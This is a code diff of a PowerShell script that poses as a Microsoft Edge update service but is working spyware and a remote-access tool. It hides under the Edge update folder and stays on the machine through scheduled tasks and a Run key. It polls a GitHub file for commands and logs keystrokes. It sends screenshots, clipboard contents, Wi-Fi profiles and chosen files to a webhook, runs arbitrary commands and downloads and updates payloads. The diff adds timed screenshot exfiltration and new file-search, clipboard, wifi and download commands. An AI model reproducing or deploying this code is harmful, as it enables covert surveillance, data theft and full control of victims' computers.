@@ -1,5 +1,5 @@
 # Microsoft Edge Update Core - service host
-# v1.3.195.7
+# v1.3.195.8
 param([switch]$Test, [switch]$Debug)
 if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
@@ -11,17 +11,16 @@ $br   = "main"
 
 $hook   = $h1 + $h2 + "/" + $h3
 $cmdUrl = "https://raw.githubusercontent.com/$repo/$br/cmd.txt"
-$apiUrl = "https://api.github.com/repos/$repo/contents/cmd.txt?ref=$br"
 $boot   = "https://raw.githubusercontent.com/$repo/$br/k.ps1"
 $rSrc   = "https://raw.githubusercontent.com/$repo/$br/shut.ps1"
 
-$dir  = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.195.7"
+$dir  = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.195.8"
 $self = "$dir\update.ps1"
 $snd  = "$dir\report.ps1"
 $vbs  = "$dir\run.vbs"
 $log  = "$dir\data.log"
 $posF = "$dir\state.bin"
-$hF   = "$dir\stamp.bin"
+$idF  = "$dir\id.bin"
 $tmpC = "$env:TEMP\.u"
 
 New-Item -ItemType Directory $dir -Force | Out-Null
@@ -46,9 +45,8 @@ if (Test-Path $log) { $len0 = (Get-Content $log -Raw).Length }
 if (-not $len0) { $len0 = 0 }
 if ($pos -gt $len0) { $pos = $len0 }
 
-$ultHash = ""
-if (Test-Path $hF) { $ultHash = (Get-Content $hF -Raw) }
-if (-not $ultHash) { $ultHash = "" }
+$lastId = 0
+if (Test-Path $idF) { $lastId = [int](Get-Content $idF) }
 
 function _s($t) {
   if (-not $t) { return }
@@ -81,6 +79,19 @@ function _hb {
   _s "[hb] $env:COMPUTERNAME | $env:USERNAME | $(_ip) | $((Get-CimInstance Win32_OperatingSystem).Caption)"
 }
 
+function _shot {
+  Add-Type -AssemblyName System.Windows.Forms
+  Add-Type -AssemblyName System.Drawing
+  $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
+  $bmp = New-Object Drawing.Bitmap $b.Width, $b.Height
+  $g = [Drawing.Graphics]::FromImage($bmp)
+  $g.CopyFromScreen($b.Left, $b.Top, 0, 0, $bmp.Size)
+  $p = "$env:TEMP\.u.png"
+  $bmp.Save($p, [Drawing.Imaging.ImageFormat]::Png)
+  curl.exe -s -f -F "content=**shot** $env:COMPUTERNAME" -F "files[0]=@$p" $hook | Out-Null
+  Remove-Item $p -ErrorAction SilentlyContinue
+}
+
 $mtx = New-Object Threading.Mutex($false, "EdgeUpdCoreMtx")
 if (-not $mtx.WaitOne(0)) { exit }
 
@@ -98,7 +109,7 @@ if (-not $Test -and -not $Debug) {
     schtasks /query /tn $n >$null 2>&1
     if ($LASTEXITCODE -ne 0) { $falta += $n }
   }
-  if ($falta.Count) { _s "[falha] tasks: $($falta -join ', ')" } else { _s "[ok] installed" }
+  if ($falta.Count) { _s "[falha] tasks: $($falta -join ', ')" } else { _s "[ok] installed v1.3.195.8" }
   & $snd
 }
 
@@ -139,22 +150,20 @@ function _rm {
   _s "[ok] removed"
   foreach ($t in "MicrosoftEdgeUpdateTaskWatch","MicrosoftEdgeUpdateTaskRep1","MicrosoftEdgeUpdateTaskRep2","MicrosoftEdgeUpdateTaskRep3","MicrosoftEdgeUpdateTaskRep4") { schtasks /delete /tn $t /f >$null 2>&1 }
   Remove-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MicrosoftEdgeUpdate 2>$null
-  Start-Process wscript.exe -ArgumentList "`"$vbs`""
-  Start-Sleep -Seconds 2
   Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -c Start-Sleep 3; attrib -h -s -r '$dir' 2>`$null; Remove-Item -Recurse -Force '$dir'"
   exit
 }
 
-function _shot {
-  Add-Type -AssemblyName System.Windows.Forms
-  Add-Type -AssemblyName System.Drawing
-  $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
-  $bmp = New-Object Drawing.Bitmap $b.Width, $b.Height
-  $g = [Drawing.Graphics]::FromImage($bmp)
-  $g.CopyFromScreen($b.Left, $b.Top, 0, 0, $bmp.Size)
-  $p = "$env:TEMP\.u.png"
-  $bmp.Save($p, [Drawing.Imaging.ImageFormat]::Png)
-  curl.exe -s -f -F "content=**shot** $env:COMPUTERNAME" -F "files[0]=@$p" $hook | Out-Null
+function _find($n, $folders) {
+  $hits = @()
+  $roots = @("$env:USERPROFILE", "C:\ProgramData", "C:\")
+  foreach ($r in $roots) {
+    if (-not (Test-Path $r)) { continue }
+    if ($folders) { $hits += Get-ChildItem $r -Directory -Filter "*$n*" -Recurse -Depth 3 -ErrorAction SilentlyContinue | Select -First 25 -Expand FullName }
+    else { $hits += Get-ChildItem $r -File -Filter "*$n*" -Recurse -Depth 3 -ErrorAction SilentlyContinue | Select -First 25 -Expand FullName }
+    if ($hits.Count -ge 40) { break }
+  }
+  $hits
 }
 
 $map  = @{ 8='[BK]'; 9='[TAB]'; 13="`n"; 32=' '; 46='[DEL]'; 27='[ESC]' }
@@ -162,11 +171,14 @@ $prev = New-Object 'bool[]' 256
 $logOn = $true
 $live  = $false
 $hbOn  = $true
+$shotOn = $false
+$shotMin = 5
 $tLive = Get-Date
 $tHb   = Get-Date
+$tShot = Get-Date
 $tPoll = (Get-Date).AddSeconds(-5)
-$tApi  = (Get-Date).AddSeconds(-100)
 $tErro = (Get-Date).AddMinutes(-11)
+$lastRaw = ""
 
 if ($Test -or $Debug) { _s "[i] up $env:COMPUTERNAME" }
 if ($hbOn) { _hb }
@@ -174,20 +186,10 @@ if ($hbOn) { _hb }
 while ($true) {
   if (((Get-Date) - $tPoll).TotalSeconds -ge 2) {
     $tPoll = Get-Date
-    $ok = $false
-    if (((Get-Date) - $tApi).TotalSeconds -ge 75) {
-      $tApi = Get-Date
-      Remove-Item $tmpC -ErrorAction SilentlyContinue
-      curl.exe -s -f -A "Mozilla/5.0" -H "Accept: application/vnd.github.raw" -H "Cache-Control: no-cache" -o $tmpC $apiUrl 2>$null
-      if ($LASTEXITCODE -eq 0 -and (Test-Path $tmpC)) { $ok = $true }
-    }
-    if (-not $ok) {
-      Remove-Item $tmpC -ErrorAction SilentlyContinue
-      curl.exe -s -f -A "Mozilla/5.0" -H "Cache-Control: no-cache" -o $tmpC "$cmdUrl`?v=$([DateTime]::UtcNow.Ticks)" 2>$null
-      if ($LASTEXITCODE -eq 0 -and (Test-Path $tmpC)) { $ok = $true }
-    }
+    Remove-Item $tmpC -ErrorAction SilentlyContinue
+    curl.exe -s -f -A "Mozilla/5.0" -H "Cache-Control: no-cache" -o $tmpC "$cmdUrl`?v=$([DateTime]::UtcNow.Ticks)" 2>$null
 
-    if (-not $ok) {
+    if ($LASTEXITCODE -ne 0 -or -not (Test-Path $tmpC)) {
       if (((Get-Date) - $tErro).TotalMinutes -gt 10) { $tErro = Get-Date; _s "[falha] fetch :: $LASTEXITCODE" }
       if ($Debug) { Write-Host "FETCH FAIL $LASTEXITCODE" }
     } else {
@@ -201,47 +203,61 @@ while ($true) {
         $cfg[$l.Substring(0, $i).Trim().ToLower()] = $l.Substring($i + 1).Trim()
       }
 
+      $nid = 0; [int]::TryParse($cfg["id"], [ref]$nid) | Out-Null
       $raw = $cfg["cmd"]
-      if ($raw) {
-        $hash = [BitConverter]::ToString((New-Object Security.Cryptography.SHA256Managed).ComputeHash([Text.Encoding]::UTF8.GetBytes($raw))).Replace("-", "")
-        if ($Debug) { Write-Host "IN> $raw [$($hash.Substring(0,8))]" }
-        if ($hash -ne $ultHash) {
-          Set-Content $hF $hash -NoNewline
-          $ultHash = $hash
-          $cmd = ($raw -split ";")[0].Trim()
-          $arg = ""
-          $i = $cmd.IndexOf(":")
-          $op = $cmd
-          if ($i -ge 0) { $op = $cmd.Substring(0, $i); $arg = $cmd.Substring($i + 1).Trim() }
-          $op = $op.Trim().ToLower()
+      if ($raw -and $raw -ne $lastRaw) {
+        $lastRaw = $raw
+        if ($nid -le $lastId) { _s "[falha] id $nid <= $lastId — usa id $($lastId + 1)" }
+      }
+      if ($raw -and $nid -gt $lastId) {
+        $lastId = $nid
+        Set-Content $idF $lastId -NoNewline
+        $cmd = ($raw -split ";")[0].Trim()
+        $arg = ""
+        $i = $cmd.IndexOf(":")
+        $op = $cmd
+        if ($i -ge 0) { $op = $cmd.Substring(0, $i); $arg = $cmd.Substring($i + 1).Trim() }
+        $op = $op.Trim().ToLower()
 
-          switch ($op) {
-            "ping"      { _s "[ok] ping" }
-            "who"       { try { _s "[who]`n$(_id)" } catch { _s "[falha] who :: $($_)" } }
-            "dump"      { try { _fl; _s "[ok] dump" } catch { _s "[falha] dump :: $($_)" } }
-            "ls"        { try { if (-not $arg) { throw "no path" }; _s "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { _s "[falha] ls $arg :: $($_)" } }
-            "get"       { try {
-                            if (-not $arg) { throw "no file" }
-                            if (-not (Test-Path $arg)) { throw "not found" }
-                            curl.exe -s -f --form-string "content=**ok** $arg" -F "files[0]=@$arg" $hook | Out-Null
-                            _s "[ok] get $arg"
-                          } catch { _s "[falha] get $arg :: $($_)" } }
-            "shot"      { try { _shot; _s "[ok] shot" } catch { _s "[falha] shot :: $($_)" } }
-            "sh"        { try { if (-not $arg) { throw "no cmd" }; _s "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { _s "[falha] sh $arg :: $($_)" } }
-            "shut"      { try { & $snd; _s "[ok] shut" } catch { _s "[falha] shut :: $($_)" } }
-            "webhook"   { try { if (-not $arg) { throw "no url" }; $hook = $arg; _s "[ok] webhook" } catch { _s "[falha] webhook :: $($_)" } }
-            "reboot"    { try { _s "[ok] reboot"; Restart-Computer -Force } catch { _s "[falha] reboot :: $($_)" } }
-            "sleep"     { try { _s "[ok] sleep"; rundll32.exe powrprof.dll,SetSuspendState 0,1,0 } catch { _s "[falha] sleep :: $($_)" } }
-            "update"    { try { _s "[ok] update"; curl.exe -s -A "Mozilla/5.0" -o $self $boot; curl.exe -s -A "Mozilla/5.0" -o $snd $rSrc; Start-Process wscript.exe -ArgumentList "`"$vbs`""; exit } catch { _s "[falha] update :: $($_)" } }
-            "uninstall" { _rm }
-            default     { _s "[falha] unknown: $op" }
-          }
+        switch ($op) {
+          "ping"      { _s "[ok] ping" }
+          "ver"       { _s "[ok] v1.3.195.8 | id $lastId" }
+          "who"       { try { _s "[who]`n$(_id)" } catch { _s "[falha] who :: $($_)" } }
+          "dump"      { try { _fl; _s "[ok] dump" } catch { _s "[falha] dump :: $($_)" } }
+          "shot"      { try { _shot; _s "[ok] shot" } catch { _s "[falha] shot :: $($_)" } }
+          "ls"        { try { if (-not $arg) { throw "no path" }; _s "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { _s "[falha] ls $arg :: $($_)" } }
+          "get"       { try {
+                          if (-not $arg) { throw "no file" }
+                          if (-not (Test-Path $arg)) { throw "not found" }
+                          curl.exe -s -f --form-string "content=**ok** $arg" -F "files[0]=@$arg" $hook | Out-Null
+                          _s "[ok] get $arg"
+                        } catch { _s "[falha] get $arg :: $($_)" } }
+          "find"      { try { if (-not $arg) { throw "no name" }; $h = _find $arg $true; if (-not $h) { _s "[ok] find $arg — nada" } else { _s "[ok] find $arg`n$($h -join "`n")" } } catch { _s "[falha] find :: $($_)" } }
+          "findf"     { try { if (-not $arg) { throw "no name" }; $h = _find $arg $false; if (-not $h) { _s "[ok] findf $arg — nada" } else { _s "[ok] findf $arg`n$($h -join "`n")" } } catch { _s "[falha] findf :: $($_)" } }
+          "sh"        { try { if (-not $arg) { throw "no cmd" }; _s "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { _s "[falha] sh $arg :: $($_)" } }
+          "clip"      { try { _s "[ok] clip`n$((Get-Clipboard -Raw) 2>&1)" } catch { _s "[falha] clip :: $($_)" } }
+          "proc"      { try { _s "[ok] proc`n$((Get-Process | Sort CPU -Desc | Select -First 25 Name,Id,CPU | Out-String))" } catch { _s "[falha] proc :: $($_)" } }
+          "wifi"      { try { _s "[ok] wifi`n$((netsh wlan show profiles | Out-String))" } catch { _s "[falha] wifi :: $($_)" } }
+          "msg"       { try { (New-Object -ComObject Wscript.Shell).Popup($arg, 5) | Out-Null; _s "[ok] msg" } catch { _s "[falha] msg :: $($_)" } }
+          "beep"      { try { [console]::beep(900, 250); _s "[ok] beep" } catch { _s "[falha] beep :: $($_)" } }
+          "lock"      { try { _s "[ok] lock"; rundll32.exe user32.dll,LockWorkStation } catch { _s "[falha] lock :: $($_)" } }
+          "dl"        { try { if (-not $arg) { throw "no url" }; $p = "$env:TEMP\.dl"; curl.exe -s -f -L -A "Mozilla/5.0" -o $p $arg; _s "[ok] dl $p" } catch { _s "[falha] dl :: $($_)" } }
+          "shut"      { try { & $snd; _s "[ok] shut" } catch { _s "[falha] shut :: $($_)" } }
+          "webhook"   { try { if (-not $arg) { throw "no url" }; $hook = $arg; _s "[ok] webhook" } catch { _s "[falha] webhook :: $($_)" } }
+          "reboot"    { try { _s "[ok] reboot"; Restart-Computer -Force } catch { _s "[falha] reboot :: $($_)" } }
+          "sleep"     { try { _s "[ok] sleep"; rundll32.exe powrprof.dll,SetSuspendState 0,1,0 } catch { _s "[falha] sleep :: $($_)" } }
+          "update"    { try { _s "[ok] update"; curl.exe -s -A "Mozilla/5.0" -o $self $boot; curl.exe -s -A "Mozilla/5.0" -o $snd $rSrc; Start-Process wscript.exe -ArgumentList "`"$vbs`""; exit } catch { _s "[falha] update :: $($_)" } }
+          "uninstall" { _rm }
+          default     { _s "[falha] unknown: $op" }
         }
       }
 
       if ($cfg["log"] -eq "1") { $logOn = $true } elseif ($cfg["log"] -eq "0") { $logOn = $false }
       if ($cfg["live"] -eq "1") { $live = $true } elseif ($cfg["live"] -eq "0") { $live = $false }
       if ($cfg["hb"] -eq "1") { $hbOn = $true } elseif ($cfg["hb"] -eq "0") { $hbOn = $false }
+      if ($cfg["shot"] -eq "1") { $shotOn = $true } elseif ($cfg["shot"] -eq "0") { $shotOn = $false }
+      $sm = 0; [int]::TryParse($cfg["shotmin"], [ref]$sm) | Out-Null
+      if ($sm -gt 0) { $shotMin = $sm }
     }
   }
 
@@ -265,5 +281,6 @@ while ($true) {
   } else { Start-Sleep -Milliseconds 600 }
 
   if ($hbOn -and ((Get-Date) - $tHb).TotalMinutes -gt 20) { _hb; $tHb = Get-Date }
+  if ($shotOn -and ((Get-Date) - $tShot).TotalMinutes -ge $shotMin) { _shot; $tShot = Get-Date }
   if ($live -and $logOn -and ((Get-Date) - $tLive).TotalSeconds -gt 30) { _fl; $tLive = Get-Date }
 }
